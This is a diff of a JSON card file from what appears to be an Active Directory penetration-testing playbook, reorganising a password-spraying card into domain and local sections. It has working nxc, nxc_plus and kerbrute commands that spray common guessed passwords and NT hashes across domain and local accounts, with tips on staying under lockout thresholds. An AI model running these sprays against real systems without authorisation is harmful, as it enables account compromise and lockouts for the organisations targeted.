@@ -22132,17 +22132,8 @@
   "commands": [
    {
     "cmd": "nxc smb $DC_IP -u 'user' -p 'password' --pass-pol",
-    "explanation": "Read the domain password policy. Everything else on this card waits on this output"
-   },
-   {
-    "cmd": "nxc_plus -t $DC_IP -U ~/loot/users_domain.txt -p '<PASS>' -d '<DOMAIN>' --spray",
-    "explanation": "The Active cred's password against every name in ~/loot/users_domain.txt - lockout-safe, one attempt per account per round. Pick a list pair in Active cred to spray the lists, or type a guess over <PASS>",
-    "note": "~/loot/users_domain.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
-   },
-   {
-    "cmd": "nxc smb $DC_IP -u ~/loot/users_domain.txt -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
-    "explanation": "Fallback: plain nxc if nxc_plus is missing or errors. --continue-on-success is required, or nxc stops at the first valid pair",
-    "note": "~/loot/users_domain.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
+    "explanation": "Read the domain password policy. Everything else on this card waits on this output",
+    "section": "DOMAIN SPRAY"
    }
   ],
   "links": [
@@ -22193,7 +22184,7 @@
    }
   ],
   "expected": "--pass-pol prints Minimum password length, Password history, Lockout threshold, Lockout observation window and Reset account lockout counter. A spray prints one line per user: a plus marker and the username for a valid pair, STATUS_LOGON_FAILURE for a wrong password, STATUS_ACCOUNT_LOCKED_OUT for an account you have just broken.",
-  "interpretation": "Read the threshold literally before anything else. A lockout threshold of 0 means lockout is disabled and you can spray freely; any non-zero value is a hard budget of that many failures per account within the observation window, and each spray spends exactly one. With a threshold of 5, three attempts is a sane ceiling, and then you wait out the observation window - that window is the period over which failures are counted, so waiting really does reset the counter and is a legitimate tactic rather than a formality. The thing that can end your attempt outright is locking the one credential you were issued: that account is almost certainly in users.txt and a spray will burn its attempts along with everyone else's. Take it out of the list, or spend its attempts knowingly. One password against many accounts is the safe shape and is all this card does; many passwords against one account is not, and no amount of --continue-on-success makes it safe. Two success variants are easy to misread: STATUS_PASSWORD_MUST_CHANGE and STATUS_ACCOUNT_RESTRICTION both mean the password is correct and only the logon path is restricted, so record them as hits. Finally, the three candidate passwords here are patterns, not facts about this domain - anything you have actually seen in a share, a script, a policy or a comment beats a guess, and the password policy you just read tells you which guesses are even possible.",
+  "interpretation": "Read the threshold literally before anything else. A lockout threshold of 0 means lockout is disabled and you can spray freely; any non-zero value is a hard budget of that many failures per account within the observation window, and each spray spends exactly one. With a threshold of 5, three attempts is a sane ceiling, and then you wait out the observation window - that window is the period over which failures are counted, so waiting really does reset the counter and is a legitimate tactic rather than a formality. The thing that can end your attempt outright is locking the one credential you were issued: that account is almost certainly in users.txt and a spray will burn its attempts along with everyone else's. Take it out of the list, or spend its attempts knowingly. One password against many accounts is the safe shape and is all this card does; many passwords against one account is not, and no amount of --continue-on-success makes it safe. Two success variants are easy to misread: STATUS_PASSWORD_MUST_CHANGE and STATUS_ACCOUNT_RESTRICTION both mean the password is correct and only the logon path is restricted, so record them as hits. Finally, the guesses here are patterns, not facts about this domain - anything you have actually seen in a share, a script, a policy or a comment beats a guess, and the password policy you just read tells you which guesses are even possible.",
   "decision": [
    {
     "set": "done_find",
@@ -22216,32 +22207,73 @@
    {
     "cmd": "net accounts /domain",
     "explanation": "Lockout threshold and observation window straight from the domain, before you spray anything",
-    "env": "windows"
+    "env": "windows",
+    "section": "DOMAIN SPRAY",
+    "fallback": true,
+    "useWhen": "you are on a domain-joined Windows box"
    },
    {
-    "cmd": "nxc smb $DC_IP -u ~/loot/users_domain.txt -p 'Password123!' -d domain.local --continue-on-success",
-    "explanation": "No password to reuse yet? Spray a guess - Password123! first",
-    "note": "~/loot/users_domain.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
+    "cmd": "nxc_plus -t $DC_IP -U users_domain.txt -p '<PASS>' -d '<DOMAIN>' --spray",
+    "explanation": "The Active cred's password against every name in users_domain.txt - lockout-safe, one attempt per account per round. Pick a list pair in Active cred to spray the lists, or type a guess over <PASS>",
+    "note": "users_domain.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Run from the folder that holds it. Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for",
+    "section": "DOMAIN SPRAY"
    },
    {
-    "cmd": "nxc smb $DC_IP -u ~/loot/users_domain.txt -p 'Season2024!' -d domain.local --continue-on-success",
-    "explanation": "Season plus year, a common corporate pattern",
-    "note": "~/loot/users_domain.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
+    "cmd": "nxc smb $DC_IP -u users_domain.txt -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
+    "explanation": "Plain nxc, same spray. --continue-on-success is required, or nxc stops at the first valid pair",
+    "section": "DOMAIN SPRAY",
+    "fallback": true,
+    "useWhen": "nxc_plus is missing or errors"
    },
    {
-    "cmd": "nxc smb $DC_IP -u ~/loot/users_domain.txt -p 'CompanyName1!' -d domain.local --continue-on-success",
-    "explanation": "Company name plus a digit, another common pattern",
-    "note": "~/loot/users_domain.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
+    "cmd": "nxc smb $DC_IP -u users_domain.txt -p 'Password123!' -d '<DOMAIN>' --continue-on-success",
+    "explanation": "One guess per round: Password123! first, then Season+year (Winter2024!), then CompanyName1! - each is one attempt per account against the lockout budget",
+    "section": "DOMAIN SPRAY",
+    "fallback": true,
+    "useWhen": "no password to reuse yet"
    },
    {
-    "cmd": "kerbrute passwordspray -d domain.local ~/loot/users_domain.txt 'Password123!' --dc $DC_IP",
-    "explanation": "Spray over Kerberos pre-authentication rather than SMB logons",
-    "note": "~/loot/users_domain.txt comes from Loot → Download lists: your domain-scope accounts plus every name you add under \"Add enumerated usernames\". Fill it first with nxc ldap --users-export, or it only holds accounts you already have a credential for - the ones least worth spraying."
+    "cmd": "kerbrute passwordspray -d '<DOMAIN>' --dc $DC_IP users_domain.txt '<PASS>'",
+    "explanation": "The same spray over Kerberos pre-authentication rather than SMB logons - the Active cred's password against every name",
+    "section": "DOMAIN SPRAY",
+    "fallback": true,
+    "useWhen": "SMB is filtered, or you want Kerberos pre-auth instead of SMB logons"
+   },
+   {
+    "cmd": "nxc smb $IP -u Administrator -p '' --local-auth",
+    "section": "LOCAL SPRAY",
+    "explanation": "Lockout check: only to see that the box answers local logons. Do not spray local creds blindly - local lockout policies exist too"
+   },
+   {
+    "cmd": "nxc smb $IP -u users_local.txt -p passwords_local.txt --local-auth --continue-on-success",
+    "section": "LOCAL SPRAY",
+    "explanation": "Every local user against every local password, on this box's own SAM. (Pwn3d!) is local admin",
+    "note": "users_local.txt / passwords_local.txt / hashes_local.txt come from Loot → Download lists (local-scope creds). Run from the folder that holds them"
+   },
+   {
+    "cmd": "nxc_plus -t $IP -U users_local.txt -P passwords_local.txt --spray",
+    "section": "LOCAL SPRAY",
+    "fallback": true,
+    "useWhen": "you want SMB, WinRM, RDP, MSSQL and the rest tried in one go",
+    "explanation": "nxc_plus variant: every protocol, local and domain pass, never stops at a hit"
+   },
+   {
+    "cmd": "nxc smb $IP -u users_local.txt -H hashes_local.txt --local-auth --continue-on-success",
+    "section": "LOCAL SPRAY",
+    "explanation": "Hash spray: every local user against every local NT hash. A reused local Administrator hash shows (Pwn3d!) on each box that shares it"
+   },
+   {
+    "cmd": "nxc_plus -t $IP -U users_local.txt -H hashes_local.txt --spray",
+    "section": "LOCAL SPRAY",
+    "fallback": true,
+    "useWhen": "you want SMB, WinRM, RDP, MSSQL and the rest tried in one go",
+    "explanation": "nxc_plus variant of the hash spray"
    }
   ],
   "priority": 1,
   "seeAlso": null,
-  "tabSection": "Use the creds you have"
+  "tabSection": "Use the creds you have",
+  "workflow": true
  },
  {
   "id": "v3-ad-6",
